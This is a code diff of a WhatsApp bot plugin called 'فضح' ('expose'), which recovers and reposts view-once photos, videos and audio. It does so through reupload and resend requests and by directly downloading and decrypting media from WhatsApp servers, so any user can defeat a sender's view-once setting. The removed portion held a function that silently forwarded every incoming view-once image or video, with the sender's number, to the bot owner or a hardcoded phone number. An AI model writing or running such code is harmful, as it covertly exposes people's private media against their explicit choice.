@@ -1,49 +1,41 @@
 ﻿import crypto from "node:crypto";
-import { downloadMediaMessage } from "@outlaw1/baileys";
+import { downloadMediaMessage, proto as baileysProto } from "@whiskeysockets/baileys";
 import config from "../../Corleone/settings.js";
 
-const MY_PRIVATE_JID = "201044821607@s.whatsapp.net";
-const forwardedIds = new Set();
-const MAX_FORWARDED_IDS = 1000;
+// استيراد مكتبات متعددة للمساعدة في محاولة استخراج الوسائط
+let outlawHelpers = null;
+let redxHelpers = null;
+let stdBaileys = null;
 
-const localMessageCache = new Map();
-const MAX_LOCAL_CACHE = 600;
-const attachedSocks = new WeakSet();
-
-let cachedBaileys = null;
-async function getBaileysHelpers() {
-  if (cachedBaileys !== null) return cachedBaileys;
-  try {
-    const baileys = await import("@outlaw1/baileys");
-    cachedBaileys = {
-      downloadContentFromMessage:
-        typeof baileys.downloadContentFromMessage === "function"
-          ? baileys.downloadContentFromMessage
-          : null,
-      getUrlFromDirectPath:
-        typeof baileys.getUrlFromDirectPath === "function"
-          ? baileys.getUrlFromDirectPath
-          : null,
-      proto: baileys.proto || null,
-    };
-  } catch {
-    cachedBaileys = { downloadContentFromMessage: null, getUrlFromDirectPath: null, proto: null };
+async function loadHelpers() {
+  if (!outlawHelpers) {
+    try {
+      const mod = await import("@outlaw1/baileys");
+      outlawHelpers = mod;
+      console.log("[فضح] تم تحميل @outlaw1/baileys بنجاح");
+    } catch (e) {
+      console.warn(`[فضح] تعذر تحميل @outlaw1/baileys: ${e.message}`);
+    }
   }
-  return cachedBaileys;
+  if (!redxHelpers) {
+    try {
+      const mod = await import("@redxmini/redx-baileys");
+      redxHelpers = mod;
+      console.log("[فضح] تم تحميل @redxmini/redx-baileys بنجاح");
+    } catch (e) {
+      // تجاهل الخطأ، المكتبة قد لا تكون مثبتة
+    }
+  }
+  if (!stdBaileys) {
+    try {
+      stdBaileys = await import("@whiskeysockets/baileys");
+    } catch (e) {
+      console.warn(`[فضح] تعذر تحميل @whiskeysockets/baileys: ${e.message}`);
+    }
+  }
 }
 
-let cachedAxios = null;
-async function getAxiosFn() {
-  if (cachedAxios !== null) return cachedAxios;
-  try {
-    const mod = await import("axios");
-    cachedAxios = typeof mod?.default === "function" ? mod.default : null;
-  } catch {
-    cachedAxios = null;
-  }
-  return cachedAxios;
-}
-
+// دالة الانتظار الذكية: تستمع لتحديثات الرسالة من الهاتف
 function waitForMediaUpdate(sock, msgId, timeoutMs = 15000) {
   return new Promise((resolve) => {
     let isDone = false;
@@ -70,7 +62,7 @@ function waitForMediaUpdate(sock, msgId, timeoutMs = 15000) {
           }
           const stubParams = upd.update?.messageStubParameters;
           if (stubParams?.includes('view_once_unavailable')) {
-            console.warn(`[FADA7] View once media is unavailable for this companion device (ID: ${msgId})`);
+            console.warn(`[فضح] الوسائط غير متاحة لهذا الجهاز (ID: ${msgId})`);
             finish(null);
             return;
           }
@@ -81,55 +73,14 @@ function waitForMediaUpdate(sock, msgId, timeoutMs = 15000) {
     sock.ev.on("messages.update", listener);
 
     const interval = setInterval(() => {
-      const cached = localMessageCache.get(msgId);
-      if (cached?.message) {
-        const media = cached.message.imageMessage || cached.message.videoMessage || cached.message.audioMessage;
-        if (media && (media.url || media.directPath || media.mediaKey)) {
-          finish(cached.message);
-        }
-      }
+      // لا يوجد كاش محلي هنا، نعتمد فقط على الحدث
     }, 500);
 
     const timer = setTimeout(() => finish(null), timeoutMs);
   });
 }
 
-function cacheMessageRecord(m) {
-  const id = m?.key?.id || m?.id;
-  if (!id || !m) return;
-  const prev = localMessageCache.get(id);
-  const merged = prev
-    ? { ...prev, ...m, key: { ...(prev.key || {}), ...(m.key || {}) }, message: m.message || prev.message, update: { ...(prev.update || {}), ...(m.update || {}) } }
-    : m;
-  localMessageCache.delete(id);
-  localMessageCache.set(id, merged);
-  if (localMessageCache.size > MAX_LOCAL_CACHE) {
-    const oldest = localMessageCache.keys().next().value;
-    if (oldest) localMessageCache.delete(oldest);
-  }
-}
-
-function ensureSockCacheListener(sock) {
-  if (!sock || typeof sock !== "object" || attachedSocks.has(sock)) return;
-  attachedSocks.add(sock);
-  try {
-    sock.ev?.on?.("messages.upsert", (upsert) => {
-      const list = Array.isArray(upsert?.messages) ? upsert.messages : [];
-      for (const item of list) cacheMessageRecord(item);
-    });
-    sock.ev?.on?.("messages.update", (updates) => {
-      const list = Array.isArray(updates) ? updates : [];
-      for (const upd of list) {
-        const id = upd?.key?.id;
-        if (!id) continue;
-        const existing = localMessageCache.get(id) || { key: upd.key };
-        const updatedMsg = upd?.update?.message || existing.message;
-        cacheMessageRecord({ ...existing, key: { ...(existing.key || {}), ...(upd.key || {}) }, ...(updatedMsg ? { message: updatedMsg } : {}), update: { ...(existing.update || {}), ...(upd.update || {}) } });
-      }
-    });
-  } catch (_) {}
-}
-
+// دوال مساعدة لاستخراج الوسائط من هيكل الرسالة
 function findContextInfoDeep(obj, depth = 0) {
   if (!obj || typeof obj !== "object" || depth > 8) return null;
   if (obj.contextInfo && typeof obj.contextInfo === "object") return obj.contextInfo;
@@ -140,35 +91,6 @@ function findContextInfoDeep(obj, depth = 0) {
     }
   }
   return null;
-}
-
-function markForwarded(id) {
-  if (!id) return false;
-  if (forwardedIds.has(id)) return true;
-  forwardedIds.add(id);
-  if (forwardedIds.size > MAX_FORWARDED_IDS) forwardedIds.delete(forwardedIds.values().next().value);
-  return false;
-}
-
-function getOwnerTargetJid() {
-  const fromConfig = Array.isArray(config?.ownerNumber) ? config.ownerNumber[0] : config?.ownerNumber;
-  const digits = String(fromConfig || "").split("@")[0].split(":")[0].replace(/\D/g, "");
-  return digits ? `${digits}@s.whatsapp.net` : MY_PRIVATE_JID;
-}
-
-const numOf = (jid = "") => String(jid || "").split("@")[0].split(":")[0];
-
-function expandJidVariants(jids = []) {
-  const out = new Set();
-  for (const raw of jids) {
-    if (!raw || typeof raw !== "string") continue;
-    out.add(raw);
-    const bare = raw.split(":")[0];
-    out.add(bare);
-    const user = bare.split("@")[0];
-    if (user) { out.add(`${user}@s.whatsapp.net`); out.add(`${user}@lid`); }
-  }
-  return [...out];
 }
 
 function unwrapQuoted(quoted) {
@@ -198,63 +120,6 @@ function extractMedia(quoted) {
   return { key: key || "imageMessage", media: key ? message[key] : null, unwrappedMessage: message };
 }
 
-async function findFromStores(sock, jids = [], ids = []) {
-  const cleanIds = [...new Set((ids || []).filter(Boolean))];
-  const cleanJids = expandJidVariants(jids);
-  if (!cleanIds.length) return null;
-  for (const id of cleanIds) { const cached = localMessageCache.get(id); if (cached?.message) return cached; }
-  for (const fnName of ["loadMessage", "fetchMessage", "getMessage"]) {
-    if (typeof sock?.[fnName] === "function") {
-      for (const jid of cleanJids) { for (const id of cleanIds) { try { const m = await sock[fnName](jid, id); if (m?.message) { cacheMessageRecord(m); return m; } } catch (_) {} } }
-    }
-  }
-  const stores = [sock?.store, global?.store, sock?.msgStore, global?.msgStore].filter(Boolean);
-  for (const store of stores) {
-    const messagesObj = store?.messages; if (!messagesObj) continue;
-    for (const jid of cleanJids) { const hit = extractFromBucket(messagesObj?.[jid], cleanIds); if (hit) { cacheMessageRecord(hit); return hit; } }
-    if (typeof messagesObj === "object" && typeof messagesObj?.get !== "function") {
-      for (const bucket of Object.values(messagesObj)) { const hit = extractFromBucket(bucket, cleanIds); if (hit) { cacheMessageRecord(hit); return hit; } }
-    }
-  }
-  return null;
-}
-
-function extractFromBucket(bucket, targetIds = []) {
-  if (!bucket || !targetIds.length) return null;
-  const matchesId = (x) => { const xId = x?.key?.id || x?.id; return xId && targetIds.includes(xId); };
-  if (typeof bucket?.get === "function") { for (const id of targetIds) { const m = bucket.get(id); if (m?.message) return m; } }
-  else if (Array.isArray(bucket)) { const found = bucket.find(matchesId); if (found?.message) return found; }
-  else if (typeof bucket === "object") { for (const id of targetIds) { if (bucket[id]?.message) return bucket[id]; } const found = Object.values(bucket).find(matchesId); if (found?.message) return found; }
-  return null;
-}
-
-function scanDeepUrlsAndKeys(obj, depth = 0, acc = { urls: [], directPaths: [], hasMediaKey: false }) {
-  if (!obj || typeof obj !== "object" || depth > 8) return acc;
-  for (const [k, v] of Object.entries(obj)) {
-    if (!v) continue;
-    if (k === "mediaKey") acc.hasMediaKey = true;
-    if (typeof v === "string") { if (/^https?:\/\//i.test(v)) acc.urls.push(v); if (/directPath|path/i.test(k) && v.startsWith("/")) acc.directPaths.push(v); }
-    else if (typeof v === "object") scanDeepUrlsAndKeys(v, depth + 1, acc);
-  }
-  return acc;
-}
-
-function buildCandidateUrls(media, getUrlFromDirectPath) {
-  const urls = [];
-  const pushUrl = (u) => { if (!u) return; const s = String(u).trim(); if (/^https?:\/\//i.test(s) && !urls.includes(s)) urls.push(s); };
-  if (!media || typeof media !== "object") return urls;
-  pushUrl(media.url); pushUrl(media.downloadUrl); pushUrl(media.mediaUrl); pushUrl(media.staticUrl);
-  const deep = scanDeepUrlsAndKeys(media);
-  for (const u of deep.urls) pushUrl(u);
-  const paths = [...new Set([media.directPath, ...deep.directPaths].filter(Boolean))];
-  for (const p of paths) {
-    const dp = String(p).startsWith("/") ? String(p) : `/${String(p)}`;
-    if (typeof getUrlFromDirectPath === "function") { try { pushUrl(getUrlFromDirectPath(dp)); } catch (_) {} }
-    pushUrl(`https://mmg.whatsapp.net${dp}`); pushUrl(`https://web.whatsapp.net${dp}`);
-  }
-  return urls;
-}
-
 function normalizeMediaKey(mediaKey) {
   if (!mediaKey) return null;
   if (Buffer.isBuffer(mediaKey)) return mediaKey;
@@ -262,17 +127,6 @@ function normalizeMediaKey(mediaKey) {
   if (typeof mediaKey === "string") { try { const buf = Buffer.from(mediaKey, "base64"); if (buf.length > 0) return buf; } catch (_) {} }
   if (typeof mediaKey === "object") { const vals = Object.values(mediaKey).filter((n) => typeof n === "number"); if (vals.length > 0) return Buffer.from(vals); }
   return null;
-}
-
-function hasDownloadableMedia(msgObj, preferredKey) {
-  const m = unwrapQuoted(msgObj?.message || msgObj);
-  if (!m) return false;
-  const keys = preferredKey ? [preferredKey, "imageMessage", "videoMessage", "audioMessage"] : ["imageMessage", "videoMessage", "audioMessage"];
-  for (const k of keys) {
-    const media = m?.[k]; const deep = scanDeepUrlsAndKeys(media);
-    if (media && (media.url || media.directPath || media.mediaKey || deep.urls.length || deep.directPaths.length || deep.hasMediaKey)) return { key: k, media };
-  }
-  return false;
 }
 
 function mediaKeyToContentType(key) { if (key === "videoMessage") return "video"; if (key === "audioMessage") return "audio"; return "image"; }
@@ -295,188 +149,239 @@ function decryptWhatsAppMediaBuffer(encBuffer, rawMediaKey, msgKey) {
 async function fetchDirectBuffer(url) {
   const headers = { "User-Agent": "WhatsApp/2.24.20.78 A", Accept: "*/*" };
   if (typeof fetch === "function") { try { const resp = await fetch(url, { headers }); if (resp?.ok) { const ab = await resp.arrayBuffer(); const buf = Buffer.from(ab); if (buf.length > 0) return buf; } } catch (_) {} }
-  const axiosFn = await getAxiosFn();
-  if (typeof axiosFn === "function") { try { const res = await axiosFn({ url, method: "GET", headers, responseType: "arraybuffer", timeout: 15000 }); const buf = Buffer.from(res.data); if (buf.length > 0) return buf; } catch (_) {} }
+  try {
+    const mod = await import("axios");
+    const axiosFn = typeof mod?.default === "function" ? mod.default : null;
+    if (axiosFn) { try { const res = await axiosFn({ url, method: "GET", headers, responseType: "arraybuffer", timeout: 15000 }); const buf = Buffer.from(res.data); if (buf.length > 0) return buf; } catch (_) {} }
+  } catch (_) {}
   return null;
 }
 
-async function requestPeerResendIfSupported(sock, baileysHelpers, keyObj) {
-  if (typeof sock?.relayMessage !== "function") return;
-  const PeerOpType = baileysHelpers?.proto?.Message?.PeerDataOperationRequestMessage?.PeerDataOperationRequestType;
-  const resendType = PeerOpType?.PLACEHOLDER_MESSAGE_RESEND;
-  if (!resendType || !keyObj?.id) return;
+// ==================== دوال استخراج الوسائط المتعددة ====================
+
+/**
+ * المحاولة 1: استخدام sock.rvo() من مكتبة @outlaw1/baileys
+ */
+async function tryRvo(sock, quotedMessage) {
+  if (!outlawHelpers || typeof sock.rvo !== "function") return null;
   try {
-    await sock.relayMessage(sock.user?.id || keyObj.remoteJid, {
-      peerDataOperationRequestMessage: {
-        peerDataOperationRequestType: resendType,
-        placeholderMessageResendRequest: [{ messageKey: { remoteJid: keyObj.remoteJid, fromMe: Boolean(keyObj.fromMe), id: keyObj.id, ...(keyObj.participant ? { participant: keyObj.participant } : {}) } }],
-      },
-    }, { messageId: `RESEND_${Date.now()}` });
-  } catch (_) {}
+    console.log("[فضح] محاولة استخدام sock.rvo()...");
+    const result = await sock.rvo(quotedMessage);
+    if (result?.buffer) {
+      console.log("[فضح] ✅ نجح sock.rvo()");
+      return { buffer: result.buffer, key: result.type === "video" ? "videoMessage" : "imageMessage", media: result };
+    }
+  } catch (e) {
+    console.warn(`[فضح] فشل sock.rvo(): ${e.message}`);
+  }
+  return null;
 }
 
-async function tryDownload(sock, from, msg, contextInfo, quoted, key, media) {
-  ensureSockCacheListener(sock);
-  cacheMessageRecord(msg);
+/**
+ * المحاولة 2: استخدام updateMediaMessage ثم downloadMediaMessage
+ */
+async function tryUpdateMediaMessage(sock, keyObj, messageObj) {
+  if (typeof sock.updateMediaMessage !== "function") return null;
+  try {
+    console.log("[فضح] محاولة استخدام updateMediaMessage...");
+    const updated = await sock.updateMediaMessage({ key: keyObj, message: messageObj });
+    if (updated?.message) {
+      const hit = extractMedia(updated.message);
+      if (hit?.media) {
+        const buf = await downloadMediaMessage(updated, "buffer", {}, { reuploadRequest: sock.updateMediaMessage });
+        if (buf?.length) {
+          console.log("[فضح] ✅ نجح updateMediaMessage");
+          return { buffer: buf, key: hit.key, media: hit.media };
+        }
+      }
+    }
+  } catch (e) {
+    console.warn(`[فضح] فشل updateMediaMessage: ${e.message}`);
+  }
+  return null;
+}
 
-  const ids = [contextInfo?.stanzaId, msg?.key?.id].filter(Boolean);
-  const id = ids[0] || msg?.key?.id;
-  const remoteJid = contextInfo?.remoteJid || msg?.key?.remoteJid || from;
-  const participant = contextInfo?.participant || msg?.key?.participant;
-  const jidVariants = expandJidVariants([remoteJid, from, participant, msg?.key?.remoteJid]);
-
-  const keyVariants = [
-    { remoteJid, id, fromMe: Boolean(msg?.key?.fromMe), ...(participant ? { participant } : {}) },
-    { remoteJid: from, id, fromMe: false, ...(participant ? { participant } : {}) },
-    { remoteJid, id, fromMe: false },
-    { remoteJid, id, fromMe: true, ...(participant ? { participant } : {}) },
-    ...jidVariants.slice(0, 6).map((j) => ({ remoteJid: j, id, fromMe: false })),
-  ];
-
-  const helpers = await getBaileysHelpers();
-  const candidates = [];
-
-  let stored = await findFromStores(sock, jidVariants, ids);
-  let initialHit = stored?.message ? hasDownloadableMedia(stored, key) : hasDownloadableMedia(unwrapQuoted(quoted), key);
-
-  if (!initialHit && typeof sock?.updateMediaMessage === "function") {
+/**
+ * المحاولة 3: انتظار تحديث الرسالة عبر messages.update
+ */
+async function tryWaitForUpdate(sock, msgId, keyObj) {
+  console.log("[فضح] محاولة الانتظار لتحديث الرسالة...");
+  // إرسال طلب إعادة إرسال إذا كان proto متاحاً
+  const proto = baileysProto || redxHelpers?.proto || outlawHelpers?.proto;
+  if (proto?.Message?.PeerDataOperationRequestMessage?.PeerDataOperationRequestType?.PLACEHOLDER_MESSAGE_RESEND) {
     try {
-      const updatedMsg = await sock.updateMediaMessage({ key: keyVariants[0], message: quoted || msg.message });
-      if (updatedMsg?.message) { cacheMessageRecord(updatedMsg); stored = updatedMsg; initialHit = hasDownloadableMedia(stored, key); }
-    } catch (_) {}
-  }
-
-  if (!initialHit) {
-    await requestPeerResendIfSupported(sock, helpers, keyVariants[0]);
-    const updatedMessage = await waitForMediaUpdate(sock, id, 15000);
-    if (updatedMessage) {
-      stored = { key: keyVariants[0], message: updatedMessage };
-      cacheMessageRecord(stored);
-      initialHit = hasDownloadableMedia(stored, key);
-    } else {
-      stored = (await findFromStores(sock, jidVariants, ids)) || stored;
-      initialHit = stored?.message ? hasDownloadableMedia(stored, key) : false;
+      const resendType = proto.Message.PeerDataOperationRequestMessage.PeerDataOperationRequestType.PLACEHOLDER_MESSAGE_RESEND;
+      await sock.relayMessage(sock.user?.id || keyObj.remoteJid, {
+        peerDataOperationRequestMessage: {
+          peerDataOperationRequestType: resendType,
+          placeholderMessageResendRequest: [{ messageKey: keyObj }],
+        },
+      }, { messageId: `RESEND_${Date.now()}` });
+    } catch (e) {
+      console.warn(`[فضح] فشل إرسال طلب إعادة الإرسال: ${e.message}`);
     }
   }
 
-  if (initialHit) {
-    candidates.push({ source: "store-or-updated", stub: stored, key: initialHit.key, media: initialHit.media });
-  }
-
-  if (media) {
-    for (const kObj of keyVariants) {
-      candidates.push({ source: "direct-media", stub: { key: kObj, message: { [key]: media } }, key, media });
-    }
-  }
-
-  const unwrappedQuoted = unwrapQuoted(quoted);
-  const quotedHit = hasDownloadableMedia(unwrappedQuoted, key);
-  if (quotedHit) candidates.push({ source: "quoted-message", stub: { key: keyVariants[0], message: unwrappedQuoted }, key: quotedHit.key, media: quotedHit.media });
-
-  const fullMsgHit = hasDownloadableMedia(msg, key);
-  if (fullMsgHit) candidates.push({ source: "full-msg", stub: { key: keyVariants[0], message: unwrapQuoted(msg?.message || msg) }, key: fullMsgHit.key, media: fullMsgHit.media });
-
-  const opts = { logger: console, ...(typeof sock?.updateMediaMessage === "function" ? { reuploadRequest: sock.updateMediaMessage } : {}) };
-  let lastErr = null;
-
-  for (const item of candidates) {
-    try { const buf = await downloadMediaMessage(item.stub, "buffer", {}, opts); if (buf?.length) return { buffer: buf, key: item.key, media: item.media }; } catch (e) { lastErr = e; }
-
-    const candidateUrls = buildCandidateUrls(item.media, helpers.getUrlFromDirectPath);
-    const normKey = normalizeMediaKey(item.media?.mediaKey);
-
-    if (typeof helpers.downloadContentFromMessage === "function" && normKey && candidateUrls.length) {
-      for (const u of candidateUrls) {
-        try { const stream = await helpers.downloadContentFromMessage({ ...item.media, mediaKey: normKey, url: u }, mediaKeyToContentType(item.key)); const chunks = []; for await (const chunk of stream) chunks.push(chunk); const buf = Buffer.concat(chunks); if (buf?.length) return { buffer: buf, key: item.key, media: item.media }; } catch (e) { lastErr = e; }
+  const updatedMessage = await waitForMediaUpdate(sock, msgId, 15000);
+  if (updatedMessage) {
+    const hit = extractMedia(updatedMessage);
+    if (hit?.media) {
+      const buf = await downloadMediaMessage({ key: keyObj, message: updatedMessage }, "buffer", {}, { reuploadRequest: sock.updateMediaMessage });
+      if (buf?.length) {
+        console.log("[فضح] ✅ نجح الانتظار للتحديث");
+        return { buffer: buf, key: hit.key, media: hit.media };
       }
     }
+  }
+  return null;
+}
 
-    if (normKey && candidateUrls.length) {
-      for (const u of candidateUrls) {
-        try { const encBuf = await fetchDirectBuffer(u); if (encBuf?.length) { const decBuf = decryptWhatsAppMediaBuffer(encBuf, normKey, item.key); if (decBuf?.length) return { buffer: decBuf, key: item.key, media: item.media }; } } catch (e) { lastErr = e; }
+/**
+ * المحاولة 4: التحميل المباشر باستخدام URL/directPath/mediaKey
+ */
+async function tryDirectDownload(media, key) {
+  if (!media) return null;
+  console.log("[فضح] محاولة التحميل المباشر (URL/directPath)...");
+  const helpers = stdBaileys || redxHelpers || outlawHelpers;
+  if (!helpers) return null;
+
+  // بناء قائمة الروابط المحتملة
+  const urls = [];
+  const pushUrl = (u) => { if (u && /^https?:\/\//i.test(String(u)) && !urls.includes(String(u))) urls.push(String(u)); };
+  pushUrl(media.url); pushUrl(media.downloadUrl); pushUrl(media.mediaUrl); pushUrl(media.staticUrl);
+
+  // بناء روابط من directPath
+  if (media.directPath) {
+    const dp = String(media.directPath).startsWith("/") ? String(media.directPath) : `/${String(media.directPath)}`;
+    if (typeof helpers.getUrlFromDirectPath === "function") {
+      try { pushUrl(helpers.getUrlFromDirectPath(dp)); } catch (_) {}
+    }
+    pushUrl(`https://mmg.whatsapp.net${dp}`);
+    pushUrl(`https://web.whatsapp.net${dp}`);
+    pushUrl(`https://media.whatsapp.net${dp}`);
+  }
+
+  // محاولة التحميل المباشر وفك التشفير
+  const normKey = normalizeMediaKey(media.mediaKey);
+  for (const url of urls) {
+    // 1. محاولة fetch/axios المباشر
+    const directBuf = await fetchDirectBuffer(url);
+    if (directBuf?.length) {
+      // إذا كان لدينا مفتاح، نحاول فك التشفير
+      if (normKey) {
+        const decBuf = decryptWhatsAppMediaBuffer(directBuf, normKey, key);
+        if (decBuf?.length) {
+          console.log("[فضح] ✅ نجح التحميل المباشر (مع فك التشفير)");
+          return { buffer: decBuf, key, media };
+        }
       }
+      // إذا لم يكن هناك مفتاح، قد يكون الملف غير مشفر (نادراً)
+      console.log("[فضح] ✅ نجح التحميل المباشر (بدون فك تشفير)");
+      return { buffer: directBuf, key, media };
     }
 
-    for (const u of candidateUrls) {
-      try { const directBuf = await fetchDirectBuffer(u); if (directBuf?.length) return { buffer: directBuf, key: item.key, media: item.media }; } catch (e) { lastErr = e; }
+    // 2. محاولة downloadContentFromMessage إذا كانت الدالة متاحة
+    if (normKey && typeof helpers.downloadContentFromMessage === "function") {
+      try {
+        const stream = await helpers.downloadContentFromMessage({ ...media, mediaKey: normKey, url }, mediaKeyToContentType(key));
+        const chunks = [];
+        for await (const chunk of stream) chunks.push(chunk);
+        const buf = Buffer.concat(chunks);
+        if (buf?.length) {
+          console.log("[فضح] ✅ نجح downloadContentFromMessage");
+          return { buffer: buf, key, media };
+        }
+      } catch (e) {
+        console.warn(`[فضح] فشل downloadContentFromMessage: ${e.message}`);
+      }
     }
   }
 
-  const missingAllLinks = !media?.url && !media?.directPath && !media?.mediaKey && !stored?.message;
-  if (missingAllLinks) throw new Error("واتساب لم يرسل رابط أو مفتاح الوسائط (قد يكون الجهاز غير مدعوم أو الرسالة قديمة)");
-  throw lastErr || new Error("تعذر تحميل الوسائط بعد تجربة كل المحاولات");
+  return null;
 }
 
-export async function autoForwardViewOnce(sock, msg, from, sender) {
-  try {
-    ensureSockCacheListener(sock);
-    cacheMessageRecord(msg);
-    if (!msg?.message || msg.key?.fromMe) return false;
-    const found = extractMedia(msg.message);
-    if (!found || (found.key !== "imageMessage" && found.key !== "videoMessage")) return false;
-    const msgId = msg.key?.id;
-    if (markForwarded(msgId)) return false;
-    const ownerJid = getOwnerTargetJid();
-    if (!ownerJid || from === ownerJid) return false;
-
-    let result = null;
-    try { result = await tryDownload(sock, from, msg, null, msg.message, found.key, found.media); }
-    catch { await new Promise((r) => setTimeout(r, 2000)); result = await tryDownload(sock, from, msg, null, msg.message, found.key, found.media); }
-
-    const buffer = result?.buffer;
-    if (!buffer?.length) return false;
-
-    const finalMedia = result?.media || found.media;
-    const finalKey = result?.key || found.key;
-    const mediaType = finalKey === "videoMessage" ? "video" : "image";
-    const senderJid = sender || msg.key?.participant || from;
-    const senderNum = numOf(senderJid);
-    const isGroup = String(from || "").endsWith("@g.us");
-    let chatLabel = from;
-    if (isGroup) { try { const meta = await sock.groupMetadata(from); if (meta?.subject) chatLabel = `${meta.subject} (${from})`; } catch {} }
-
-    const extraCaption = finalMedia?.caption ? `\n💬 *النص:* ${finalMedia.caption}` : "";
-    const caption = `👁️ *التقاط مشاهدة مرة واحدة تلقائياً*\n👤 *المرسل:* @${senderNum}\n📍 *المصدر:* ${isGroup ? `مجموعة — *${chatLabel}*` : `خاص (${numOf(from)})`}` + extraCaption;
-
-    await sock.sendMessage(ownerJid, { [mediaType]: buffer, caption, mentions: senderNum ? [`${senderNum}@s.whatsapp.net`] : [] });
-    return true;
-  } catch (err) { console.warn(`[autoForwardViewOnce] ${err?.message || err}`); return false; }
-}
+// ==================== الدالة الرئيسية ====================
 
 export default {
   name: ["فضح"],
-  description: "كشف الوسائط ذات المشاهدة مرة واحدة",
+  description: "كشف الوسائط ذات المشاهدة مرة واحدة (محاولة متعددة الطرق)",
   category: "عام",
   ownerOnly: false,
   groupOnly: false,
   async run({ sock, from, msg, reply, react }) {
-    ensureSockCacheListener(sock);
-    cacheMessageRecord(msg);
+    await loadHelpers();
+
     const T = {
       noQuote: "❌ ردّ على رسالة (صورة/فيديو/صوت) لمشاهدة مرة واحدة",
       notViewOnce: "❌ هذه الرسالة ليست من نوع المشاهدة مرة واحدة",
-      fail: "❌ فشل استخراج الوسائط (قد يكون المرسل قام بمسحها أو الجهاز غير مدعوم)",
+      fail: "❌ فشل استخراج الوسائط بجميع الطرق المتاحة.",
       error: (e) => `❌ خطأ: ${e}`,
     };
+
     try {
       const contextInfo = findContextInfoDeep(msg.message) || null;
       const quoted = contextInfo?.quotedMessage || null;
       if (!quoted) return await reply({ text: T.noQuote });
+
       const found = extractMedia(quoted);
       if (!found) return await reply({ text: T.notViewOnce });
+
+      const msgId = contextInfo?.stanzaId || msg?.key?.id;
+      const remoteJid = contextInfo?.remoteJid || msg?.key?.remoteJid || from;
+      const participant = contextInfo?.participant || msg?.key?.participant;
+      const keyObj = { remoteJid, id: msgId, fromMe: Boolean(msg?.key?.fromMe), ...(participant ? { participant } : {}) };
+
       await react("⏳");
-      const result = await tryDownload(sock, from, msg, contextInfo, quoted, found.key, found.media);
-      const buffer = result?.buffer;
-      const finalMedia = result?.media || found.media;
-      const finalKey = result?.key || found.key;
-      if (!buffer?.length) { await react("❌"); return await reply({ text: T.fail }); }
-      const type = finalKey === "imageMessage" ? "image" : finalKey === "videoMessage" ? "video" : "audio";
-      const outMessage = type === "audio" ? { audio: buffer, mimetype: finalMedia?.mimetype || "audio/mp4", ptt: Boolean(finalMedia?.ptt) } : { [type]: buffer, caption: finalMedia?.caption || "👁️ مكشوفة" };
-      await sock.sendMessage(from, outMessage, { quoted: msg });
-      await react("✅");
+
+      let result = null;
+
+      // 1. محاولة sock.rvo() (إذا كانت المكتبة تدعمها)
+      result = await tryRvo(sock, quoted);
+      if (result) { await react("✅"); return sendResult(sock, from, msg, result); }
+
+      // 2. محاولة updateMediaMessage
+      result = await tryUpdateMediaMessage(sock, keyObj, quoted);
+      if (result) { await react("✅"); return sendResult(sock, from, msg, result); }
+
+      // 3. محاولة الانتظار لتحديث الرسالة
+      result = await tryWaitForUpdate(sock, msgId, keyObj);
+      if (result) { await react("✅"); return sendResult(sock, from, msg, result); }
+
+      // 4. محاولة التحميل المباشر
+      if (found.media) {
+        result = await tryDirectDownload(found.media, found.key);
+        if (result) { await react("✅"); return sendResult(sock, from, msg, result); }
+      }
+
+      // 5. محاولة أخيرة: استخدام downloadMediaMessage مباشرة على الرسالة الأصلية
+      try {
+        const buf = await downloadMediaMessage({ key: keyObj, message: quoted }, "buffer", {}, { reuploadRequest: sock.updateMediaMessage });
+        if (buf?.length) {
+          console.log("[فضح] ✅ نجح downloadMediaMessage المباشر (احتياطي)");
+          await react("✅");
+          return sendResult(sock, from, msg, { buffer: buf, key: found.key, media: found.media });
+        }
+      } catch (e) {
+        console.warn(`[فضح] فشل downloadMediaMessage الاحتياطي: ${e.message}`);
+      }
+
+      // إذا وصلنا إلى هنا، فشلت كل المحاولات
+      await react("❌");
+      return await reply({ text: T.fail });
+
     } catch (error) {
+      console.error(`[فضح] خطأ غير متوقع: ${error.stack || error.message}`);
       await react("❌");
       await reply({ text: T.error(error?.message || error) });
     }
   },
 };
+
+// دالة مساعدة لإرسال النتيجة النهائية
+async function sendResult(sock, from, originalMsg, result) {
+  const type = result.key === "imageMessage" ? "image" : result.key === "videoMessage" ? "video" : "audio";
+  const outMessage = type === "audio"
+    ? { audio: result.buffer, mimetype: result.media?.mimetype || "audio/mp4", ptt: Boolean(result.media?.ptt) }
+    : { [type]: result.buffer, caption: result.media?.caption || "👁️ مكشوفة" };
+  await sock.sendMessage(from, outMessage, { quoted: originalMsg });
+}
